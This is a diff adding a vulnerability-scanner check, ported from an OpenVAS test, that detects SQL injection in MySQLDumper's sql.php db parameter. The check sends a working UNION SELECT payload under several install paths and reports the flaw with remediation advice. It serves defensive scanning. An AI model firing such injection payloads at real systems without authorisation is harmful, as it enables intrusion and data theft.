@@ -1,0 +1,81 @@
+# MySQLDumper sql.php db parameter SQL injection (no CVE)
+#
+# sql.php of MySQLDumper puts its db parameter into a query without escaping it, so a UNION SELECT appended after a
+# quote adds a row to the page.
+#
+# Detection (QoD 97, read-only): under /mysqldumper, /MySQLDumper, /msd and the web root, GET
+#   sql.php?db=-'%20union%20select%201,2,CONCAT(0x4e4f43544953,<a>*<b>,0x454e44)%20from%20tblusers%20where%20'1
+# (the NVT's request with a computed marker instead of a fixed string). The page must be the MySQLDumper table view
+# ("Database" and "Table View") and contain NOCTIS<a*b>END: the product exists only if the database computed it, so a
+# page that echoes the request does not match. Only reads.
+#
+# Ported from OpenVAS/Greenbone NVT 2013/gb_mysqldumper_sql_inj_vuln.nasl (GPL-2.0-only)
+# (OID 1.3.6.1.4.1.25623.1.0.803151 family); improvement: computed proof instead of a fixed echoed string.
+uid: b4c3f640-4810-4874-8c70-4562b909756a
+name: "MySQLDumper sql.php db parameter SQL injection"
+description: |
+  sql.php of MySQLDumper does not escape the db parameter, which lets an attacker add rows to the query result.
+
+  This check requests sql.php under /mysqldumper, /MySQLDumper, /msd and the web root with a UNION SELECT that returns
+  the product of two random numbers between two fixed words, and reports the application when the MySQLDumper
+  table view contains that computed value. The request only reads.
+cves: []
+severity: medium
+category: sqli
+confidence_base: 0.30
+tags: [mysqldumper, php, sqli, union]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.mysqldumper.net/"
+  # OpenVAS/Greenbone NASL 2013/gb_mysqldumper_sql_inj_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let a = rand_int(100000, 999999);
+      let b = rand_int(100000, 999999);
+      #{ a: a, b: b, want: "NOCTIS" + (a * b) + "END" }
+    store_as: g
+
+  - id: init-inj
+    action: set_var
+    var_name: inj
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["/mysqldumper", "/MySQLDumper", "/msd", ""]
+
+  - id: inj
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/sql.php?db=-%27%20union%20select%201,2,CONCAT(0x4e4f43544953,{{g.a}}*{{g.b}},0x454e44)%20from%20tblusers%20where%20%271"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: inj
+
+  - id: verdict
+    action: script
+    code: |
+      let b = if type_of(inj.body) == "string" { inj.body } else { "" };
+      #{ ok: inj.status == 200 && stridx(b, g.want) >= 0 && stridx(b, "Database") >= 0 && stridx(b, "Table View") >= 0 }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "MySQLDumper sql.php db parameter SQL injection"
+        description: "A UNION SELECT in the db parameter of sql.php returned the product of two random numbers in the MySQLDumper table view: the database executed the injected query."
+        remediation: "Upgrade MySQLDumper to a release that escapes the db parameter, or remove the application from the web server."
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "GET {{dir}}/sql.php?db=-' union select ... on port {{port}} returned the computed value {{g.want}}"
+      stop: true
